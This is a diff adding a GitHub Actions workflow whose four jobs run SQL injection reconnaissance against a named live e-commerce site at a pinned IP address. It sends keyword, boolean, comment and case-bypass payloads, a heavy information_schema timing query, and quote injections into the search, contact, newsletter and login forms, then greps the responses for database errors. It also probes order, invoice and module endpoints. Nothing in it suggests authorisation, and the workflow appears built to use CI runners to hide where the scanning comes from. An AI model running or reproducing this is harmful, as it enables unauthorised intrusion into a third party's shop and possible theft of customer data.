@@ -1,0 +1,177 @@
+name: i14699b
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+
+  A2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() {
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|SQL syntax|mysqli|Uncaught|Fatal error|Stack trace|Unknown column|Technical error)' /tmp/b 2>/dev/null|head -1)
+            echo "R|$lbl|$out|err=$err"
+            sleep 1
+          }
+          probe "T0_AND" GET "/fr/recherche?s=AND" "" ""
+          probe "T1_OR" GET "/fr/recherche?s=OR" "" ""
+          probe "T2_LIKE" GET "/fr/recherche?s=LIKE" "" ""
+          probe "T3_SLEEP" GET "/fr/recherche?s=SLEEP" "" ""
+          probe "T4_BENCHMARK" GET "/fr/recherche?s=BENCHMARK" "" ""
+          probe "T5_UPDATEXML" GET "/fr/recherche?s=UPDATEXML" "" ""
+          probe "T6_EXP" GET "/fr/recherche?s=EXP" "" ""
+          probe "T7_SELECT" GET "/fr/recherche?s=SELECT" "" ""
+          probe "T8_UNION" GET "/fr/recherche?s=UNION" "" ""
+          probe "T9_information_schema" GET "/fr/recherche?s=information_schema" "" ""
+          probe "T10_controller" GET "/fr/recherche?s=controller" "" ""
+          probe "T11_cart" GET "/fr/recherche?s=cart" "" ""
+          probe "T12_search" GET "/fr/recherche?s=search" "" ""
+          probe "T13_guest" GET "/fr/recherche?s=guest" "" ""
+          probe "T14_id_product" GET "/fr/recherche?s=id_product" "" ""
+          probe "T15_email" GET "/fr/recherche?s=email" "" ""
+          probe "T16_%26%26" GET "/fr/recherche?s=%26%26" "" ""
+          probe "T17_%7C%7C" GET "/fr/recherche?s=%7C%7C" "" ""
+          probe "T18_%7E" GET "/fr/recherche?s=%7E" "" ""
+          probe "T19_0x7e" GET "/fr/recherche?s=0x7e" "" ""
+          probe "T20_%40%40" GET "/fr/recherche?s=%40%40" "" ""
+          probe "T21_version" GET "/fr/recherche?s=version" "" ""
+          probe "T22_database" GET "/fr/recherche?s=database" "" ""
+          probe "T23_%2D%2D" GET "/fr/recherche?s=%2D%2D" "" ""
+          probe "T24_%2F%2A" GET "/fr/recherche?s=%2F%2A" "" ""
+          probe "T25_%27" GET "/fr/recherche?s=%27" "" ""
+          probe "T26_%22" GET "/fr/recherche?s=%22" "" ""
+          probe "T27_%3B" GET "/fr/recherche?s=%3B" "" ""
+          probe "T28_%3D" GET "/fr/recherche?s=%3D" "" ""
+          probe "T29_%28%29" GET "/fr/recherche?s=%28%29" "" ""
+          probe "T30_%25" GET "/fr/recherche?s=%25" "" ""
+          probe "T31_%20" GET "/fr/recherche?s=%20" "" ""
+          probe "T32_%09" GET "/fr/recherche?s=%09" "" ""
+          probe "T33_%0A" GET "/fr/recherche?s=%0A" "" ""
+          probe "CART_GET" GET "/index.php?controller=cart" "" ""
+          probe "CTRL_GET" GET "/index.php?controller=search&s=robe" "" ""
+          probe "CTRL_GET2" GET "/index.php?controller=x&s=robe" "" ""
+          probe "CTRL_GET3" GET "/index.php?s=robe" "" ""
+          echo "===== DONE ====="
+
+
+  B2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() {
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|SQL syntax|mysqli|Uncaught|Fatal error|Stack trace|Unknown column|Technical error)' /tmp/b 2>/dev/null|head -1)
+            echo "R|$lbl|$out|err=$err"
+            sleep 1
+          }
+
+          probe "O_ampamp_like1" GET "/fr/recherche?s=1%20%26%26%201%20LIKE%201" "" ""
+          probe "O_ampamp_like2" GET "/fr/recherche?s=1%20%26%26%201%20LIKE%202" "" ""
+          probe "O_ampamp_sel" GET "/fr/recherche?s=1%20%26%26%20(SELECT%201)" "" ""
+          probe "O_pipe_sel" GET "/fr/recherche?s=1%20%7C%7C%20(SELECT%201)" "" ""
+          probe "O_case_and" GET "/fr/recherche?s=1%20aNd%201%20LiKe%201" "" ""
+          probe "O_tab_like" GET "/fr/recherche?s=1%09LIKE%091" "" ""
+          probe "O_comment_like" GET "/fr/recherche?s=1/**/LIKE/**/1" "" ""
+          probe "O_enc_and" GET "/fr/recherche?s=1%20%41ND%201%20LIKE%201" "" ""
+          probe "O_plus_like" GET "/fr/recherche?s=1+LIKE+1" "" ""
+          probe "O_heavy_count" GET "/fr/recherche?s=1%20%26%26%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20A%2Cinformation_schema.columns%20B%2Cinformation_schema.columns%20C)" "" ""
+          probe "O_subq_err" GET "/fr/recherche?s=1%20%26%26%20(SELECT%201%20FROM(SELECT%201)z)" "" ""
+          probe "O_and_word_alone" GET "/fr/recherche?s=AND" "" ""
+          probe "O_like_word_alone" GET "/fr/recherche?s=LIKE" "" ""
+          probe "O_or_word_alone" GET "/fr/recherche?s=OR" "" ""
+          probe "O_sel_word_alone" GET "/fr/recherche?s=SELECT" "" ""
+          probe "O_sleep_alone" GET "/fr/recherche?s=SLEEP" "" ""
+          probe "O_ctrl_alone" GET "/fr/recherche?s=controller" "" ""
+          probe "O_cart_alone" GET "/fr/recherche?s=cart" "" ""
+          probe "O_search_alone" GET "/fr/recherche?s=search" "" ""
+          probe "O_guest_alone" GET "/fr/recherche?s=guest-tracking" "" ""
+          probe "O_eq_alone" GET "/fr/recherche?s=a=b" "" ""
+          echo "===== DONE ====="
+
+
+  C2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() {
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|SQL syntax|mysqli|Uncaught|Fatal error|Stack trace|Unknown column|Technical error)' /tmp/b 2>/dev/null|head -1)
+            echo "R|$lbl|$out|err=$err"
+            sleep 1
+          }
+
+          probe "C_get" GET "/fr/nous-contacter" "" ""
+          probe "C_get2" GET "/index.php?controller=contact" "" ""
+          probe "C_post_benign" POST "/index.php?controller=contact" "application/x-www-form-urlencoded" "from=a%40b.co&message=bonjour&from_name=x&id_contact=1&submitMessage=1"
+          probe "C_post_quote" POST "/index.php?controller=contact" "application/x-www-form-urlencoded" "from=%27&message=bonjour&from_name=x&id_contact=1&submitMessage=1"
+          probe "C_post_amp" POST "/index.php?controller=contact" "application/x-www-form-urlencoded" "from=a%40b.co&message=1%20%26%26%201%20LIKE%201&from_name=x&id_contact=1&submitMessage=1"
+          probe "N_benign" POST "/index.php?fc=module&module=ps_emailsubscription&controller=subscription" "application/x-www-form-urlencoded" "email=a%40b.co&action=0"
+          probe "N_quote" POST "/index.php?fc=module&module=ps_emailsubscription&controller=subscription" "application/x-www-form-urlencoded" "email=%27&action=0"
+          echo "===== DONE ====="
+
+
+  D2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() {
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 25 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|SQL syntax|mysqli|Uncaught|Fatal error|Stack trace|Unknown column|Technical error)' /tmp/b 2>/dev/null|head -1)
+            echo "R|$lbl|$out|err=$err"
+            sleep 1
+          }
+
+          probe "AUTH_get" GET "/fr/connexion" "" ""
+          probe "AUTH_post_benign" POST "/fr/connexion" "application/x-www-form-urlencoded" "email=a%40b.co&password=x&submitLogin=1"
+          probe "AUTH_post_quote" POST "/fr/connexion" "application/x-www-form-urlencoded" "email=%27&password=x&submitLogin=1"
+          probe "AUTH_post_amp" POST "/fr/connexion" "application/x-www-form-urlencoded" "email=a%40b.co%27%20%26%26%201%20LIKE%201--%20-&password=x&submitLogin=1"
+          probe "ORDER_conf" GET "/index.php?controller=order-confirmation" "" ""
+          probe "ORDER_conf2" GET "/index.php?controller=order-confirmation&id_cart=1&id_order=1&key=1" "" ""
+          probe "PRINT_pdf" GET "/index.php?controller=pdf-invoice&id_order=1" "" ""
+          probe "PROD_get" GET "/index.php?controller=product&id_product=1" "" ""
+          probe "MOD_ce_ajax" GET "/modules/creativeelements/ajax.php" "" ""
+          probe "MOD_ce_ajax2" GET "/index.php?fc=module&module=creativeelements&controller=ajax" "" ""
+          echo "===== DONE ====="
+
